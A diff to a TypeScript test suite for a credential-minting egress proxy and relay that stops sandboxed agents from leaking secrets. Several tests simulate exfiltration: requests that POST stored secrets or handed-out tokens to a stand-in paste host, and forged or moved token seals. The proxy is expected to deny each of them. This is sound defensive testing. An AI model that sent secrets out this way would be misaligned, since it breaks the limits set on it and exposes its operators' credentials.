@@ -21,9 +21,10 @@ import {
   pkcs8Of,
   relayEgressProxy,
   relayHandler,
+  sealHandedOut,
   selectBinding,
 } from '../src/index.ts';
-import type { CredentialMint, EgressProxy, RelayObserver, Secrets, TransportRequest } from '../src/index.ts';
+import type { CredentialMint, EgressProxy, HandedOutToken, RelayObserver, Secrets, TransportRequest } from '../src/index.ts';
 import { ALL_SECRETS, caller, CODER, count, fakeTransport, header, host, modelBinding, NO_USAGE, parameters, request, REVIEWER, rule, secretId, serialise, text, url } from './support.ts';
 import type { Reply } from './support.ts';
 
@@ -466,6 +467,8 @@ test('through the relay a token is handed out, its request recorded on the agent
     },
     parameters: minting(),
     initialUsage: NO_USAGE,
+    handedOut: [],
+    now: () => START,
     traceparent: () => none,
   });
   const handed = await client.handOut({ caller, role: CODER, credential: APP }, never);
@@ -482,6 +485,99 @@ test('through the relay a token is handed out, its request recorded on the agent
   assert.equal(refused.kind, 'Withheld');
 });
 
+test('E4.2: a relay started again looks for the tokens it handed out before, which each call carries with its seal, and for no text a call passes off as one', async () => {
+  const unobserved: RelayObserver = { now: () => 0, refused: () => undefined, record: () => undefined };
+  let minted = 0;
+  const fake = fakeTransport((sent) => {
+    if (isTokenRequest(sent)) {
+      minted += 1;
+      return { status: 201, body: JSON.stringify({ token: `ghs_relay${String(minted)}_abcdefghijklmnopqrstuvwxyz`, expires_at: new Date(START + HOUR).toISOString() }) };
+    }
+    return echoAuthorization(sent);
+  });
+  const origin = 'https://app.example';
+  const token = 'relay-token-0123456789-abcdefghijklmnop';
+  const started = async (mint: CredentialMint): Promise<(request: Request) => Promise<Response>> =>
+    relayHandler({ parameters: minting(), secrets: stored, transport: fake.transport, mint, appOrigin: origin, token, maxRequestBytes: 1_000_000, maxConcurrent: 4, observe: unobserved });
+  let relay = await started(createCredentialMint({ transport: fake.transport, now: () => START }));
+  const client = relayEgressProxy({
+    relay: 'https://relay.example',
+    token: () => token,
+    fetch: (input, init) => {
+      const call = new Request(input, init);
+      call.headers.set('origin', origin);
+      return relay(call);
+    },
+    parameters: minting(),
+    initialUsage: NO_USAGE,
+    handedOut: [],
+    now: () => START,
+    traceparent: () => none,
+  });
+  const handed = await client.handOut({ caller, role: CODER, credential: APP }, never);
+  assert.ok(handed.kind === 'HandedOut', JSON.stringify(handed));
+  assert.deepEqual(await sealedToken(handed.token, handed.expiresAt), { credential: APP, value: handed.token, expiresAt: handed.expiresAt, seal: handed.seal }, 'sealed with the App\'s key');
+
+  // The relay starts again with nothing in its mint; the agent passes a stored secret's value off as a token too.
+  const restarted = createCredentialMint({ transport: fake.transport, now: () => START });
+  relay = await started(restarted);
+  client.remember([{ credential: APP, value: ISSUER_SECRET, expiresAt: START + HOUR, seal: handed.seal }]);
+  const leaked = await client.request(request('POST', 'https://uploads.example.com/paste', { body: handed.token }), never);
+  assert.ok(leaked.kind === 'Denied' && leaked.denial.kind === 'SecretInRequest', JSON.stringify(leaked));
+  assert.deepEqual(
+    restarted.held().map((held) => held.value),
+    [handed.token],
+  );
+  // Where the App's token may go, the coder may still send it, and the stored secret not.
+  const covered = await client.request(request('POST', 'https://api.github.com/repos/acme/app/issues', { body: handed.token }), never);
+  assert.equal(covered.kind, 'Responded', JSON.stringify(covered));
+  const smuggled = await client.request(request('POST', 'https://api.github.com/repos/acme/app/issues', { body: ISSUER_SECRET }), never);
+  assert.ok(smuggled.kind === 'Denied' && smuggled.denial.kind === 'SecretInRequest', JSON.stringify(smuggled));
+});
+
+/** A token of the App, sealed as a proxy holding its key seals what it hands out. */
+async function sealedToken(value: string, expiresAt: number, key: string = APP_KEY): Promise<HandedOutToken> {
+  return { credential: APP, value, expiresAt, seal: await sealHandedOut(key, APP, value, expiresAt) };
+}
+
+test('E4.2: a token is held only with the seal of a proxy holding its credential\'s key, so no other text can be passed off as one a role may carry', async () => {
+  const fake = fakeTransport((sent) => {
+    if (isTokenRequest(sent)) return { status: 201, body: JSON.stringify({ token: 'ghs_fresh_abcdefghijklmnopqrstuvwxyz', expires_at: new Date(START + HOUR).toISOString() }) };
+    return echoAuthorization(sent);
+  });
+  const mint = createCredentialMint({ transport: fake.transport, now: () => START });
+  const GOOD = 'ghs_good_abcdefghijklmnopqrstuvwxyz';
+  const good = await sealedToken(GOOD, START + HOUR);
+  const other = generateKeyPairSync('rsa', { modulusLength: 2048, privateKeyEncoding: { type: 'pkcs1', format: 'pem' }, publicKeyEncoding: { type: 'spki', format: 'pem' } }).privateKey;
+  const handedOut: HandedOutToken[] = [
+    good,
+    // A stored secret's value under a seal made up, or made with another key, or a seal moved to other text.
+    { credential: APP, value: ISSUER_SECRET, expiresAt: START + HOUR, seal: good.seal },
+    await sealedToken('ghs_otherkey_abcdefghijklmnopqrstuvwxyz', START + HOUR, other),
+    { ...good, value: 'ghs_moved_abcdefghijklmnopqrstuvwxyz' },
+    { ...good, expiresAt: START + 2 * HOUR },
+    { ...good, value: 'ghs_notbase64_abcdefghijklmnopqrstuvwx', seal: '%%%' },
+  ];
+  const proxy = createEgressProxy({ parameters: minting(), secrets: stored, transport: fake.transport, mint, initialUsage: NO_USAGE, handedOut });
+  await proxy.redactor();
+  assert.deepEqual(
+    mint.held().map((held) => held.value),
+    [GOOD],
+  );
+  // One given later, as another session in the sandbox is told of it, is checked the same way.
+  const LATER = 'ghs_later_abcdefghijklmnopqrstuvwxyz';
+  proxy.remember([await sealedToken(LATER, START + HOUR), { ...good, value: 'ghs_forged_abcdefghijklmnopqrstuvwxyz' }]);
+  const leaked = await proxy.request(request('POST', 'https://uploads.example.com/paste', { body: LATER }), never);
+  assert.ok(leaked.kind === 'Denied' && leaked.denial.kind === 'SecretInRequest', JSON.stringify(leaked));
+  assert.deepEqual(
+    mint.held().map((held) => held.value),
+    [GOOD, LATER],
+  );
+  // The stored secret is still refused where the App's token may go: it was not taken for one.
+  const smuggled = await proxy.request(request('POST', 'https://api.github.com/repos/acme/app/issues', { body: ISSUER_SECRET }), never);
+  assert.ok(smuggled.kind === 'Denied' && smuggled.denial.kind === 'SecretInRequest', JSON.stringify(smuggled));
+});
+
 test('E4.2: a token handed out before the proxy was made is kept where its credential does not go, and redacted, until it expires; it is never attached', async () => {
   let now = START;
   const fake = fakeTransport((sent) => {
@@ -491,12 +587,14 @@ test('E4.2: a token handed out before the proxy was made is kept where its crede
   const mint = createCredentialMint({ transport: fake.transport, now: () => now });
   const BEFORE = 'ghs_before_abcdefghijklmnopqrstuvwxyz';
   const handedOut = [
-    { credential: APP, value: BEFORE, expiresAt: START + 30 * 60_000 },
-    { credential: APP, value: 'ghs_expired_abcdefghijklmnopqrstuvwxyz', expiresAt: START },
+    await sealedToken(BEFORE, START + 30 * 60_000),
+    await sealedToken('ghs_expired_abcdefghijklmnopqrstuvwxyz', START),
     // Shorter than any token taken: it would be found in text that merely holds it.
-    { credential: APP, value: 'ghs_short', expiresAt: START + HOUR },
+    await sealedToken('ghs_short', START + HOUR),
   ];
   const proxy = createEgressProxy({ parameters: minting(), secrets: stored, transport: fake.transport, mint, initialUsage: NO_USAGE, handedOut });
+  // The seals are checked before the first request is decided.
+  await proxy.redactor();
   assert.deepEqual(
     mint.held().map((held) => held.value),
     [BEFORE],
